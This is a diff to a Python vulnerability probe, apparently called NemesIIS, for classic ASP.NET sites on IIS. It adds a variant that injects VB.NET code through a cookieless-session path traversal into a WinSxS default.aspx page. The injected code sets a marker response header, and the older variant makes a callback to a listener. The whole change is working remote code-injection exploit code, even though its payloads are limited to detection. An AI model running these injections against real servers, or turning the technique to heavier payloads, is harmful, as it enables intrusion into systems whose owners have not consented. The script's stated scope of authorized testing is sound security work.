@@ -1,8 +1,8 @@
 #!/usr/bin/env python3
-"""One-target NemesIIS callback probe for an authorized classic ASP.NET site.
+"""One-target NemesIIS execution probe for an authorized classic ASP.NET site.
 
-The injected VB.NET makes one HTTP request to a listener controlled by the
-tester. It does not run an OS command, read files, or persist on the target.
+The known-page variant makes one callback. The WinSxS variant sets one response
+header. Neither variant runs an OS command, reads files, or persists.
 """
 
 import argparse
@@ -21,6 +21,7 @@ LQ = "\u201c"
 RQ = "\u201d"
 MAX_SEGMENT = 255
 TARGET_SEGMENT = 247
+WINSXS_SEGMENT_LIMIT = 252
 
 
 def parse_origin(value):
@@ -75,6 +76,38 @@ def build_path(page, callback_host, callback_port, nonce):
     return "/" + encoded + "/..%20" + page
 
 
+def build_winsxs_path(winsxs_dir, nonce):
+    """Use the cookieless-session traversal to reach a VB WinSxS ASPX page."""
+    if not re.fullmatch(r"[A-Za-z0-9_.-]+", winsxs_dir):
+        raise ValueError("WinSxS directory must be one directory name")
+    if not re.fullmatch(r"[a-f0-9]{8}", nonce):
+        raise ValueError("invalid marker nonce")
+
+    ls, lq, rq = "%E2%80%A8", "%E2%80%9C", "%E2%80%9D"
+    lines = (
+        ":" + rq + ",1)",
+        "%23If%20P=0",
+        "End%20Sub",
+        "Shared%20Sub%20New",
+        "Dim%20r=HttpContext.Current.Response",
+        "r.Headers(" + lq + "X-Marker" + rq + ")=" + lq + nonce + rq,
+        "r.End",
+        "End%20Sub",
+        "Sub%20R(__ctrl)",
+        "%23Const%20P=1",
+        "%23EndIf",
+        "'",
+    )
+    segment = ls.join(lines)
+    if len(unquote(segment)) > WINSXS_SEGMENT_LIMIT:
+        raise ValueError("injection exceeds the lab's first-segment limit")
+    return (
+        "/(X(A))/" + segment + "/..." * 8 + "/Windows/WinSxS/"
+        + winsxs_dir + "/default.aspx/" + "s" * 42
+        + "/..?" + "\\.." * 14 + "?x"
+    )
+
+
 def send_probe(target, path, timeout, insecure):
     port = target.port or (443 if target.scheme == "https" else 80)
     host_header = target.netloc
@@ -90,8 +123,23 @@ def send_probe(target, path, timeout, insecure):
         with connection:
             connection.settimeout(timeout)
             connection.sendall(request)
-            status = connection.recv(4096).split(b"\r\n", 1)[0]
-    return status.decode("latin-1", errors="replace")
+            headers = bytearray()
+            while b"\r\n\r\n" not in headers and len(headers) < 65536:
+                chunk = connection.recv(4096)
+                if not chunk:
+                    break
+                headers.extend(chunk)
+    head = bytes(headers).split(b"\r\n\r\n", 1)[0]
+    status = head.split(b"\r\n", 1)[0]
+    return status.decode("latin-1", errors="replace"), head
+
+
+def has_marker(headers, nonce):
+    return any(
+        line.partition(b":")[0].strip().lower() == b"x-marker"
+        and line.partition(b":")[2].strip() == nonce.encode("ascii")
+        for line in headers.split(b"\r\n")[1:]
+    )
 
 
 def make_handler(expected_path, event, observations):
@@ -118,30 +166,57 @@ def make_handler(expected_path, event, observations):
 def main():
     parser = argparse.ArgumentParser(description=__doc__)
     parser.add_argument("--target", required=True, help="one authorized IIS origin")
-    parser.add_argument("--page", required=True, help="existing VB-compiled ASPX path, for example /v.aspx")
-    parser.add_argument("--callback", required=True, help="HTTP origin reachable from the target")
+    route = parser.add_mutually_exclusive_group(required=True)
+    route.add_argument("--page", help="existing VB-compiled ASPX path, for example /v.aspx")
+    route.add_argument("--winsxs-dir", help="exact WinSxS component directory containing default.aspx")
+    parser.add_argument("--callback", help="HTTP origin reachable from the target; required with --page")
     parser.add_argument("--listen", default="0.0.0.0", help="local listener bind address")
-    parser.add_argument("--timeout", type=float, default=15, help="seconds to wait for callback")
+    parser.add_argument("--timeout", type=float, default=15, help="socket and callback timeout in seconds")
     parser.add_argument("--insecure", action="store_true", help="skip TLS certificate checks on target")
     parser.add_argument("--dry-run", action="store_true", help="print the request path only")
     args = parser.parse_args()
     if args.timeout <= 0:
         parser.error("timeout must be positive")
+    if args.page and not args.callback:
+        parser.error("--callback is required with --page")
+    if args.winsxs_dir and args.callback:
+        parser.error("--callback is only used with --page")
     try:
         target = parse_origin(args.target)
-        callback = parse_callback(args.callback)
-        port = callback.port or 80
-        nonce = secrets.token_hex(12)
-        path = build_path(args.page, callback.hostname, port, nonce)
+        if args.page:
+            callback = parse_callback(args.callback)
+            port = callback.port or 80
+            nonce = secrets.token_hex(12)
+            path = build_path(args.page, callback.hostname, port, nonce)
+        else:
+            nonce = secrets.token_hex(4)
+            path = build_winsxs_path(args.winsxs_dir, nonce)
     except ValueError as exc:
         parser.error(str(exc))
 
     print(f"Target: {args.target}")
-    print(f"Callback: {callback.scheme}://{callback.netloc}/n{nonce}")
-    print(f"Decoded injection segment: {len(unquote(path.split('/')[1]))} characters")
+    if args.page:
+        print(f"Callback: {callback.scheme}://{callback.netloc}/n{nonce}")
+        print(f"Decoded injection segment: {len(unquote(path.split('/')[1]))} characters")
+    else:
+        print(f"Expected response header: X-Marker: {nonce}")
+        print(f"Decoded injection segment: {len(unquote(path.split('/')[2]))} characters")
     if args.dry_run:
         print("GET " + path + " HTTP/1.1")
         return 0
+
+    if args.winsxs_dir:
+        try:
+            status, headers = send_probe(target, path, args.timeout, args.insecure)
+            print(f"Target response: {status}")
+            if has_marker(headers, nonce):
+                print("VULNERABLE: matching injected response header")
+                return 0
+            print("INCONCLUSIVE: no matching response header")
+            return 2
+        except (OSError, ssl.SSLError) as exc:
+            print(f"INCONCLUSIVE: target request failed: {exc}")
+            return 2
 
     event = threading.Event()
     observations = []
@@ -154,7 +229,7 @@ def main():
     thread = threading.Thread(target=lambda: serve_until(server, event), daemon=True)
     thread.start()
     try:
-        status = send_probe(target, path, args.timeout, args.insecure)
+        status, _ = send_probe(target, path, args.timeout, args.insecure)
         print(f"Target response: {status}")
         if event.wait(args.timeout):
             print(f"VULNERABLE: matching callback from {observations[0]}")
